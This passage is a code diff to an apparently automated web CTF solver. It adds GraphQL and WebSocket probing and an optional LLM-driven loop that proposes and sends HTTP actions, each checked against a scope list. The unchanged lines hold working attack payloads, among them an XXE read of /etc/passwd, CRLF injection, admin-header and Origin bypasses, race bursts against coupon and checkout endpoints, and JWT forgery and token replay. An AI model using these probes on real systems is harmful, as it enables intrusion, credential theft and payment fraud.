                     if tname.startswith("__"):
@@ -783,6 +1315,8 @@ def investigate_web_ctf(
                             mut_names.append(fname)
                         else:
                             field_names.append(fname)
+                            if isinstance(f, dict) and (tname == q_type_name or fname not in field_meta):
+                                field_meta[fname] = f
             except Exception:
                 pass
         # Probe typo suggestions ("Did you mean ...") when schema introspection is disabled
@@ -806,9 +1340,20 @@ def investigate_web_ctf(
         for fn in cand_fields[:8]:
             if found_valid_flag:
                 break
-            _do_req("POST", gurl, body=json.dumps({"query": f"{{{fn}}}"}), headers={"Content-Type": "application/json"}, label=f"web_graphql_query:{fn}")
+            fdef = field_meta.get(fn) or {}
+            args_list = fdef.get("args") or []
+            arg_clause = ""
+            if args_list:
+                rendered_args = [
+                    f"{a['name']}:{_build_graphql_arg_value(str(a['name']), a.get('type'), harvested_entities)}"
+                    for a in args_list[:4]
+                    if isinstance(a, dict) and a.get("name")
+                ]
+                if rendered_args:
+                    arg_clause = f"({','.join(rendered_args)})"
+            _do_req("POST", gurl, body=json.dumps({"query": f"{{{fn}{arg_clause}}}"}), headers={"Content-Type": "application/json"}, label=f"web_graphql_query:{fn}")
             if not found_valid_flag and fn in field_names:
-                _do_req("POST", gurl, body=json.dumps({"query": f"{{{fn}{{id name flag secret value email token}}}}"}), headers={"Content-Type": "application/json"}, label=f"web_graphql_obj:{fn}")
+                _do_req("POST", gurl, body=json.dumps({"query": f"{{{fn}{arg_clause}{{id name flag secret value email token}}}}"}), headers={"Content-Type": "application/json"}, label=f"web_graphql_obj:{fn}")
         for mn in mut_names[:4]:
             if found_valid_flag:
                 break
@@ -853,23 +1398,49 @@ def investigate_web_ctf(
                     hs_resp = sock.recv(2048).decode("utf-8", errors="ignore")
                     if "101" in hs_resp:
                         _check_early_win(f"WS {wurl}", f"ws_handshake:{ws_orig}", hs_resp)
-                        pl = msg.encode("utf-8")
-                        mask = os.urandom(4)
-                        hdr_b = bytearray([0x81, 0x80 | len(pl)])
-                        hdr_b.extend(mask)
-                        sock.sendall(bytes(hdr_b) + bytes(b ^ mask[i % 4] for i, b in enumerate(pl)))
-                        try:
-                            raw_f = sock.recv(4096)
-                            if len(raw_f) >= 2:
-                                ln = raw_f[1] & 0x7F
-                                off = 2
-                                if ln == 126 and len(raw_f) >= 4:
-                                    ln = struct.unpack("!H", raw_f[2:4])[0]
-                                    off = 4
-                                dec_f = raw_f[off : off + ln].decode("utf-8", errors="ignore")
-                                _check_early_win(f"WS {wurl}", f"ws_msg:{msg[:24]}", dec_f)
-                        except Exception:
-                            pass
+                        ws_msgs_to_send = [msg]
+                        # Multi-frame read: inspect any server greeting & advertised actions
+                        def _ws_recv_text() -> str:
+                            try:
+                                raw_f = sock.recv(4096)
+                                if len(raw_f) >= 2:
+                                    ln = raw_f[1] & 0x7F
+                                    off = 2
+                                    if ln == 126 and len(raw_f) >= 4:
+                                        ln = struct.unpack("!H", raw_f[2:4])[0]
+                                        off = 4
+                                    elif ln == 127 and len(raw_f) >= 10:
+                                        ln = struct.unpack("!Q", raw_f[2:10])[0]
+                                        off = 10
+                                    return raw_f[off : off + ln].decode("utf-8", errors="ignore")
+                            except Exception:
+                                pass
+                            return ""
+
+                        greeting = _ws_recv_text()
+                        if greeting:
+                            _check_early_win(f"WS {wurl}", "ws_greeting", greeting)
+                            try:
+                                g_obj = json.loads(greeting)
+                                if isinstance(g_obj, dict):
+                                    for ak in ("actions", "commands", "events", "methods"):
+                                        av = g_obj.get(ak)
+                                        if isinstance(av, list):
+                                            for item in av[:3]:
+                                                if isinstance(item, str) and len(item) <= 32:
+                                                    ws_msgs_to_send.append(json.dumps({"action": item}))
+                            except Exception:
+                                pass
+
+                        for out_msg in ws_msgs_to_send[:3]:
+                            pl = out_msg.encode("utf-8")
+                            mask = os.urandom(4)
+                            hdr_b = bytearray([0x81, 0x80 | len(pl)]) if len(pl) < 126 else bytearray([0x81, 0x80 | 126, (len(pl) >> 8) & 0xFF, len(pl) & 0xFF])
+                            hdr_b.extend(mask)
+                            sock.sendall(bytes(hdr_b) + bytes(b ^ mask[i % 4] for i, b in enumerate(pl)))
+                            dec_f = _ws_recv_text()
+                            if dec_f:
+                                _check_early_win(f"WS {wurl}", f"ws_msg:{out_msg[:24]}", dec_f)
                     sock.close()
                 except Exception:
                     pass
@@ -888,7 +1459,7 @@ def investigate_web_ctf(
     xxe_payloads = ['<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>']
 
     for fm in forms_found:
-        if found_valid_flag or counters["http_requests"] >= int(spec.budget.max_http_requests):
+        if found_valid_flag or counters["http_requests"] >= effective_http_cap:
             break
         act = fm["action"]
         meth = fm["method"]
@@ -960,7 +1531,7 @@ def investigate_web_ctf(
 
         for hvar in hdr_variants:
             for pl in payloads_to_try[:10]:
-                if found_valid_flag or counters["http_requests"] >= int(spec.budget.max_http_requests):
+                if found_valid_flag or counters["http_requests"] >= effective_http_cap:
                     break
                 form_data: dict[str, str] = {}
                 for fd in fm["fields"]:
@@ -994,7 +1565,7 @@ def investigate_web_ctf(
 
     # --- STEP 6: Interactive API / Upload / Commerce / OAuth / AI / Race / Header / Method Probing ---
     for meth, ep_url in endpoints_found:
-        if found_valid_flag or counters["http_requests"] >= int(spec.budget.max_http_requests):
+        if found_valid_flag or counters["http_requests"] >= effective_http_cap:
             break
         low_u = ep_url.lower()
         if any(seg in low_u for seg in ("/audit-verify", "/internal/vault", "/architecture/audit", "/graphql", "/ws")):
@@ -1004,10 +1575,10 @@ def investigate_web_ctf(
         if any(seg in low_u for seg in ("/batch-concurrent", "/coupon/redeem", "/checkout/confirm")):
             used_tools.append("python3:concurrent_burst")
             for bbody in ('{"parallel":6}', '{"parallel":6,"coupon":"WELCOME"}', '{"parallel":6,"amount":100}'):
-                if found_valid_flag or counters["http_requests"] >= int(spec.budget.max_http_requests):
+                if found_valid_flag or counters["http_requests"] >= effective_http_cap:
                     break
                 _do_req("POST", ep_url, body=bbody, headers={"Content-Type": "application/json"}, label="web_race_parallel")
-            if not found_valid_flag and counters["http_requests"] + 6 <= int(spec.budget.max_http_requests):
+            if not found_valid_flag and counters["http_requests"] + 6 <= effective_http_cap:
                 def _hit_once(_i: int) -> dict[str, Any]:
                     return _do_req("POST", ep_url, body='{"amount":100,"coupon":"WELCOME","quantity":1}', headers={"Content-Type": "application/json"}, label="web_race_concurrent")
                 with ThreadPoolExecutor(max_workers=6) as pool:
@@ -1125,12 +1696,34 @@ def investigate_web_ctf(
                     if not found_valid_flag and r_j.get("ok") and r_j.get("body"):
                         if "x-lang:" in r_j["body"].lower():
                             _do_req(meth, ep_url, body=json.dumps({"lang": "en\r\nX-Injected: true"}), headers={"Content-Type": "application/json"}, label="web_crlf_adapted")
+                    if (
+                        not found_valid_flag
+                        and (meth, ep_url) not in adapted_schema_endpoints
+                        and int(r_j.get("status") or 0) in (400, 422)
+                        and r_j.get("body")
+                        and counters["http_requests"] < effective_http_cap
+                    ):
+                        adapted_jb = _adapt_payload_from_validation_error(
+                            int(r_j.get("status") or 0),
+                            str(r_j.get("body") or ""),
+                            jb if isinstance(jb, dict) else {},
+                            harvested_entities,
+                        )
+                        if adapted_jb and adapted_jb != jb:
+                            adapted_schema_endpoints.add((meth, ep_url))
+                            _do_req(
+                                meth,
+                                ep_url,
+                                body=json.dumps(adapted_jb),
+                                headers={"Content-Type": "application/json"},
+                                label="web_api_schema_adapted",
+                            )
 
         # D. Method Tampering & Trusted Header Bypass on protected/error endpoints
         prev = visited_gets.get(ep_url)
         if not found_valid_flag and (prev is None or prev.get("status") in (401, 403, 405)):
             for alt_m in ("PUT", "PATCH", "POST", "GET", "DELETE", "OPTIONS"):
-                if alt_m == meth or found_valid_flag or counters["http_requests"] >= int(spec.budget.max_http_requests):
+                if alt_m == meth or found_valid_flag or counters["http_requests"] >= effective_http_cap:
                     continue
                 _do_req(alt_m, ep_url, body=("{}" if alt_m in ("POST", "PUT", "PATCH") else None), headers={"Content-Type": "application/json"}, label=f"web_method_swap:{alt_m}")
             rel_only = urllib.parse.urlparse(ep_url).path
@@ -1144,7 +1737,7 @@ def investigate_web_ctf(
                 {"X-User-Role": "admin"},
                 {"Origin": "https://evil.example"},
             ):
-                if found_valid_flag or counters["http_requests"] >= int(spec.budget.max_http_requests):
+                if found_valid_flag or counters["http_requests"] >= effective_http_cap:
                     break
                 _do_req(meth if meth != "WS" else "GET", ep_url, body=("{}" if meth in ("POST", "PUT", "PATCH") else None), headers={"Content-Type": "application/json", **bh}, label="web_header_bypass")
 
@@ -1153,11 +1746,14 @@ def investigate_web_ctf(
 
     # --- STEP 7: Discovery Sweep, Credential/Token/PIN Replay & JWT Forgery ---
     for extra_ep in ("/public-jwk", "/.well-known/jwks.json", "/token/expired", "/api/me", "/robots.txt", "/metrics", "/debug/env"):
-        if found_valid_flag or counters["http_requests"] >= int(spec.budget.max_http_requests):
+        if found_valid_flag or counters["http_requests"] >= effective_http_cap:
             break
-        eu = _resolve_challenge_url(extra_ep, target_url, origin, base_prefix)
-        if eu and eu not in visited_gets:
-            visited_gets[eu] = _do_req("GET", eu, label=f"web_wellknown:{extra_ep}")
+        if _is_gateway_prefix(base_prefix) and extra_ep not in ("/robots.txt", "/.well-known/jwks.json"):
+            ep_u = _resolve_challenge_url(extra_ep, target_url, origin, base_prefix)
+            if ep_u:
+                _do_req("GET", ep_u, label=f"web_wellknown:{extra_ep}")
+        else:
+            _do_get_candidates(extra_ep, label=f"web_wellknown:{extra_ep}")
 
     # Replay leaked Bearer tokens, cracked short hashes/PINs, and discovered secret tokens
     replay_targets = [u for _, u in endpoints_found if any(k in u.lower() for k in ("admin", "vault", "api", "account", "profile", "me", "unlock", "pin", "login", "reset"))] or [target_url]
@@ -1195,10 +1791,229 @@ def investigate_web_ctf(
         for tok in jwt_seeds:
             for jlbl, forged in _forge_jwt_variants(tok, discovered_pubkeys, discovered_secrets, discovered_kids)[:14]:
                 for rt in replay_targets[:3]:
-                    if found_valid_flag or counters["http_requests"] >= int(spec.budget.max_http_requests):
+                    if found_valid_flag or counters["http_requests"] >= effective_http_cap:
                         break
                     _do_req("GET", rt, headers={"Authorization": f"Bearer {forged}"}, label=jlbl)
-                    if not found_valid_flag and counters["http_requests"] < int(spec.budget.max_http_requests):
+                    if not found_valid_flag and counters["http_requests"] < effective_http_cap:
                         _do_req("GET", rt, headers={"Cookie": f"token={forged}; access_token={forged}; session={forged}"}, label=f"{jlbl}_cookie")
+
+    # Optional closed-loop diagnostic reasoning stage (enabled only when ai_assist=True)
+    llm_enabled = bool(getattr(spec, "ai_assist", False) or os.environ.get("STRIX_CTF_LLM_SOLVER") == "1")
+    if not found_valid_flag and llm_enabled and counters["http_requests"] < int(spec.budget.max_http_requests):
+        effective_http_cap = max(effective_http_cap, min(int(spec.budget.max_http_requests), counters["http_requests"] + 16))
+        try:
+            from intelligence.llm_reasoner import LLMSpecialistReasoner, get_shared_reasoner
+
+            active_reasoner = reasoner or (
+                LLMSpecialistReasoner() if os.environ.get("PYTEST_CURRENT_TEST") else get_shared_reasoner()
+            )
+            max_turns = max(1, min(3, int(getattr(spec, "ai_max_turns", 3) or 3)))
+            ai_profile = str(getattr(spec, "ai_profile", "BALANCED") or "BALANCED")
+            main_excerpt_raw = landing_html
+            if "<main" in landing_html.lower():
+                m_main = re.search(r"<main\b[\s\S]*?</main>", landing_html, re.I)
+                if m_main:
+                    main_excerpt_raw = m_main.group(0)
+            main_excerpt = strip_html_boilerplate(main_excerpt_raw)
+            chars_saved = max(0, len(main_excerpt_raw) - len(main_excerpt))
+            llm_tel: dict[str, Any] = {
+                "enabled": True,
+                "turns": 0,
+                "live_turns": 0,
+                "fallback_turns": 0,
+                "mock_turns": 0,
+                "actions_executed": 0,
+                "duplicate_actions_skipped": 0,
+                "prompt_tokens": 0,
+                "completion_tokens": 0,
+                "tokens_used": 0,
+                "cache_hits": 0,
+                "api_requests_count": 0,
+                "estimated_cost_usd": 0.0,
+                "time_to_first_evidence_ms": None,
+                "time_to_verified_ms": None,
+                "execution_class": "NO_ACTION",
+                "early_stop_reason": "",
+                "html_boilerplate_chars_saved": chars_saved,
+                "providers_used": [],
+                "models_used": [],
+                "solved_by_llm": False,
+                "offline_fallback": False,
+                "latency_ms": 0.0,
+            }
+            seen_action_sigs: set[str] = set()
+            llm_turn_observations: list[dict[str, Any]] = []
+            consecutive_stagnant_turns = 0
+            for turn_idx in range(1, max_turns + 1):
+                if found_valid_flag or counters["http_requests"] >= effective_http_cap:
+                    break
+                high_signal_obs = _select_prioritized_observations(response_history, llm_turn_observations)
+                prop = active_reasoner.propose_web_investigation_actions(
+                    challenge_title=spec.title,
+                    challenge_description=spec.description,
+                    target_url=target_url,
+                    base_prefix=base_prefix,
+                    landing_html_excerpt=main_excerpt[:2400],
+                    forms=[
+                        {
+                            "action": f.get("action"),
+                            "method": f.get("method"),
+                            "fields": [
+                                {"name": fd.get("name"), "type": fd.get("type"), "placeholder": fd.get("placeholder"), "value": fd.get("value")}
+                                for fd in (f.get("fields") or [])[:12]
+                            ],
+                        }
+                        for f in forms_found[:8]
+                    ],
+                    endpoints=[f"{m} {u}" for m, u in endpoints_found[:25]],
+                    cookies_summary="; ".join(str(c)[:100] for c in observed_cookies[-6:]),
+                    jwts_summary="; ".join(str(j)[:120] for j in discovered_jwts[:3]),
+                    prior_turn_observations=high_signal_obs,
+                    turn_index=turn_idx,
+                    max_actions=5,
+                    profile=ai_profile,
+                )
+                llm_tel["turns"] += 1
+                is_cache_hit = bool(prop.get("cache_hit", False))
+                if is_cache_hit:
+                    llm_tel["cache_hits"] += 1
+                pt_turn = int(prop.get("prompt_tokens") or 0)
+                ct_turn = int(prop.get("completion_tokens") or 0)
+                tot_turn = int(prop.get("tokens_used") or (pt_turn + ct_turn))
+                llm_tel["prompt_tokens"] += pt_turn
+                llm_tel["completion_tokens"] += ct_turn
+                llm_tel["tokens_used"] += tot_turn
+                llm_tel["estimated_cost_usd"] = round(
+                    llm_tel["estimated_cost_usd"] + float(prop.get("estimated_cost_usd") or 0.0),
+                    8,
+                )
+                llm_tel["latency_ms"] = round(llm_tel["latency_ms"] + float(prop.get("latency_ms") or 0.0), 2)
+                prov_name = str(prop.get("provider") or "").strip()
+                mod_name = str(prop.get("model") or "").strip()
+                if prov_name and prov_name not in llm_tel["providers_used"]:
+                    llm_tel["providers_used"].append(prov_name)
+                if mod_name and mod_name not in llm_tel["models_used"]:
+                    llm_tel["models_used"].append(mod_name)
+
+                prov_low = prov_name.lower()
+                is_fb = bool(prop.get("offline_fallback")) or prov_low == "offline"
+                is_mock = (not is_fb) and prov_low.startswith(("mock", "local_mock"))
+                if is_fb:
+                    llm_tel["fallback_turns"] += 1
+                    llm_tel["offline_fallback"] = True
+                elif is_mock:
+                    llm_tel["mock_turns"] += 1
+                    if not is_cache_hit:
+                        llm_tel["api_requests_count"] += 1
+                elif prop.get("ok") or prov_name:
+                    llm_tel["live_turns"] += 1
+                    if not is_cache_hit:
+                        llm_tel["api_requests_count"] += 1
+
+                if is_fb or not prop.get("actions"):
+                    if not llm_tel["early_stop_reason"]:
+                        llm_tel["early_stop_reason"] = "offline_fallback" if is_fb else "empty_actions"
+                    break
+                executed_any = False
+                turn_has_novel_response = False
+                for act in prop["actions"]:
+                    if found_valid_flag or counters["http_requests"] >= effective_http_cap:
+                        break
+                    am = str(act.get("method") or "GET").upper()
+                    apath = str(act.get("path") or "/")
+                    resolved = _resolve_challenge_url(apath, target_url, origin, base_prefix)
+                    if not resolved:
+                        continue
+                    qdict = act.get("query") if isinstance(act.get("query"), dict) else {}
+                    if qdict:
+                        sep = "&" if "?" in resolved else "?"
+                        resolved = f"{resolved}{sep}{urllib.parse.urlencode(qdict, doseq=True)}"
+                    ok_auth, _why = spec.scope.is_url_authorized(resolved)
+                    if not ok_auth:
+                        continue
+                    ct = str(act.get("content_type") or "application/json")
+                    raw_body = act.get("body")
+                    body_out: str | None = None
+                    if am in ("POST", "PUT", "PATCH", "DELETE") and raw_body is not None:
+                        if isinstance(raw_body, dict):
+                            body_out = (
+                                urllib.parse.urlencode(raw_body, doseq=True)
+                                if "x-www-form-urlencoded" in ct
+                                else json.dumps(raw_body)
+                            )
+                        else:
+                            body_out = str(raw_body)
+                    sig = f"{am}|{resolved}|{ct}|{body_out or ''}"
+                    if sig in seen_action_sigs:
+                        llm_tel["duplicate_actions_skipped"] += 1
+                        continue
+                    seen_action_sigs.add(sig)
+                    hdrs = dict(act.get("headers") or {})
+                    if body_out is not None and "Content-Type" not in hdrs:
+                        hdrs["Content-Type"] = ct
+                    resp_act = _do_req(am, resolved, body=body_out, headers=hdrs, label=f"llm_diag_t{turn_idx}")
+                    llm_tel["actions_executed"] += 1
+                    executed_any = True
+                    if resp_act.get("novel_fp"):
+                        turn_has_novel_response = True
+                    obs_a = resp_act.get("obs_entry")
+                    if isinstance(obs_a, dict):
+                        llm_turn_observations.append(obs_a)
+                    if (
+                        not found_valid_flag
+                        and am in ("POST", "PUT", "PATCH")
+                        and isinstance(raw_body, dict)
+                        and int(resp_act.get("status") or 0) in (415, 422)
+                        and counters["http_requests"] < effective_http_cap
+                    ):
+                        alt_ct = (
+                            "application/x-www-form-urlencoded"
+                            if "application/json" in ct.lower()
+                            else "application/json"
+                        )
+                        alt_body = (
+                            urllib.parse.urlencode(raw_body, doseq=True)
+                            if "x-www-form-urlencoded" in alt_ct
+                            else json.dumps(raw_body)
+                        )
+                        alt_hdrs = {**hdrs, "Content-Type": alt_ct}
+                        resp_alt = _do_req(am, resolved, body=alt_body, headers=alt_hdrs, label=f"llm_diag_t{turn_idx}_altct")
+                        llm_tel["actions_executed"] += 1
+                        if resp_alt.get("novel_fp"):
+                            turn_has_novel_response = True
+                        obs_alt = resp_alt.get("obs_entry")
+                        if isinstance(obs_alt, dict):
+                            llm_turn_observations.append(obs_alt)
+                    if found_valid_flag:
+                        llm_tel["solved_by_llm"] = True
+                        used_tools.append("llm_web_reasoner")
+                        break
+                if found_valid_flag:
+                    break
+                if not executed_any:
+                    llm_tel["early_stop_reason"] = "no_novel_actions"
+                    break
+                if turn_has_novel_response:
+                    consecutive_stagnant_turns = 0
+                else:
+                    consecutive_stagnant_turns += 1
+                    if consecutive_stagnant_turns >= 2:
+                        llm_tel["early_stop_reason"] = "duplicate_observations"
+                        break
+
+            llm_tel["execution_class"] = _classify_execution_class(
+                providers_used=llm_tel["providers_used"],
+                live_turns=llm_tel["live_turns"],
+                fallback_turns=llm_tel["fallback_turns"],
+                mock_turns=llm_tel["mock_turns"],
+            )
+            if first_evidence_ts is not None:
+                llm_tel["time_to_first_evidence_ms"] = round((first_evidence_ts - investigate_start_ts) * 1000.0, 2)
+            if verified_ts is not None:
+                llm_tel["time_to_verified_ms"] = round((verified_ts - investigate_start_ts) * 1000.0, 2)
+            ev_llm = store.store_evidence(spec.challenge_id, "llm_reasoning_telemetry", "LLMSpecialistReasoner:web", json.dumps(llm_tel, indent=2))
+            ev_ids.append(ev_llm["evidence_id"])
+        except Exception as _llm_exc:
+            store.store_evidence(spec.challenge_id, "llm_reasoning_telemetry", "LLMSpecialistReasoner:web", json.dumps({"enabled": True, "error": str(_llm_exc)[:240]}))
 
     return blobs, sorted(set(used_tools)), ev_ids, f"Interactive Web CTF investigator executed {counters['http_requests']} scoped HTTP/WS probes ({len(blobs)} outputs)."
